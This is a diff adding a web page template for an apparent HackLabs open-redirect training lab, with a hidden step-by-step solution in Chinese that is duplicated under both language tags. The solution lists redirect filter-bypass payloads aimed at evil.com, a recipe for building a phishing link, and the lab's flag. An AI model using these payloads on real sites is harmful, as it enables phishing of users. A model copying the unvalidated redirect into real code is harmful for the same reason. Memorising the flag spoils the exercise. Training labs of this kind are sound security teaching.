@@ -1,0 +1,97 @@
+{% extends "base.html" %}
+{% block title %}开放重定向 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  <div class="hl-card mb-4">
+    <div class="text-xs text-gray-500 dark:text-gray-400 mb-4" data-i18n="or_desc">
+      此门户在用户完成操作后进行重定向。目标参数未经过验证。
+    </div>
+    <form method="GET" action="/open_redirect" class="space-y-4">
+      <div>
+        <label class="block text-xs text-gray-500 dark:text-gray-400 mb-1 font-medium" data-i18n="lbl_target_url">目标 URL</label>
+        <input type="text" name="url" placeholder="https://ejemplo.com/dashboard"
+               data-i18n-placeholder="ph_redirect_url"
+               class="hl-input font-mono" autocomplete="off" />
+      </div>
+      <button type="submit" class="btn-primary">
+        <i class="ph ph-arrow-right text-sm"></i> <span data-i18n="btn_go">跳转至目标</span>
+      </button>
+    </form>
+  </div>
+</div>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>漏洞利用步骤</h3>
+    <ol>
+      <li>找到存在漏洞的端点：<code>/open_redirect?url=</code> 接受一个 URL 并重定向用户。</li>
+      <li>使用 curl 验证重定向：
+        <pre>curl -v "http://TARGET_IP/open_redirect?url=https://evil.com"</pre>
+        在 HTTP 302 响应中查找 <code>Location: https://evil.com</code> 头。</li>
+      <li><strong>简单模式：</strong> 无过滤 — 任何外部 URL 均可：
+        <pre>/open_redirect?url=https://evil.com</pre></li>
+      <li><strong>中等模式：</strong> 阻止以外部 <code>http://</code> 或 <code>https://</code> 开头的 URL。使用协议相对路径绕过：
+        <pre># 协议相对路径 — 浏览器重定向至 http://evil.com
+/open_redirect?url=//evil.com
+
+# 反斜杠 — 浏览器将 \ 规范化为 / → //evil.com
+/open_redirect?url=/\evil.com</pre></li>
+      <li><strong>困难模式：</strong> 阻止外部域名 + 协议相对路径（<code>//</code>）。使用反斜杠绕过：
+        <pre># 过滤器检查 startswith("//") 但未检查 "/\\"
+# 浏览器将 \ 规范化为 / → Location: //evil.com → 外部重定向
+/open_redirect?url=/\evil.com</pre></li>
+      <li>在 Burp Suite Repeater 中验证：
+        <pre>GET /open_redirect?url=/\evil.com HTTP/1.1
+Host: TARGET_IP
+
+# 响应：HTTP 302 Location: /\evil.com
+# 浏览器规范化为 //evil.com → 重定向至 evil.com</pre></li>
+      <li>构建逼真的钓鱼链接：
+        <pre>http://TARGET_IP/open_redirect?url=//evil.com/login</pre>
+        受害者看到可信域名并点击，却进入了攻击者的网站。</li>
+      <li>通过检查外部重定向时的响应头获取专用 flag：
+        <pre>curl -I "{{ target_base }}/open_redirect?url=//evil.com"
+# X-HackLabs-Flag: HL{0p3n_r3d1r3c7_ph15h1n9_0wn3d}</pre></li>
+    </ol>
+    <h3>工具</h3>
+    <div><span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span> <span class="tools-badge">浏览器开发者工具</span></div>
+  </div>
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>漏洞利用步骤</h3>
+    <ol>
+      <li>找到存在漏洞的端点：<code>/open_redirect?url=</code> 接受一个 URL 并重定向用户。</li>
+      <li>使用 curl 验证重定向：
+        <pre>curl -v "http://TARGET_IP/open_redirect?url=https://evil.com"</pre>
+        在 HTTP 302 响应中查找 <code>Location: https://evil.com</code> 头。</li>
+      <li><strong>简单模式：</strong> 无过滤 — 任何外部 URL 均可：
+        <pre>/open_redirect?url=https://evil.com</pre></li>
+      <li><strong>中等模式：</strong> 阻止以外部 <code>http://</code> 或 <code>https://</code> 开头的 URL。使用协议相对路径绕过：
+        <pre># 协议相对路径 — 浏览器重定向至 http://evil.com
+/open_redirect?url=//evil.com
+
+# 反斜杠 — 浏览器将 \ 规范化为 / → //evil.com
+/open_redirect?url=/\evil.com</pre></li>
+      <li><strong>困难模式：</strong> 阻止外部域名 + 协议相对路径（<code>//</code>）。使用反斜杠绕过：
+        <pre># 过滤器检查 startswith("//") 但未检查 "/\\"
+# 浏览器将 \ 规范化为 / → Location: //evil.com → 外部重定向
+/open_redirect?url=/\evil.com</pre></li>
+      <li>在 Burp Suite Repeater 中验证：
+        <pre>GET /open_redirect?url=/\evil.com HTTP/1.1
+Host: TARGET_IP
+
+# 响应：HTTP 302 Location: /\evil.com
+# 浏览器规范化为 //evil.com → 重定向至 evil.com</pre></li>
+      <li>构建逼真的钓鱼链接：
+        <pre>http://TARGET_IP/open_redirect?url=//evil.com/login</pre>
+        受害者看到可信域名并点击，却进入了攻击者的网站。</li>
+      <li>通过检查外部重定向时的响应头获取专用 flag：
+        <pre>curl -I "{{ target_base }}/open_redirect?url=//evil.com"
+# X-HackLabs-Flag: HL{0p3n_r3d1r3c7_ph15h1n9_0wn3d}</pre></li>
+    </ol>
+    <h3>工具</h3>
+    <div><span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span> <span class="tools-badge">浏览器开发者工具</span></div>
+  </div>
+</div>
+{% endblock %}
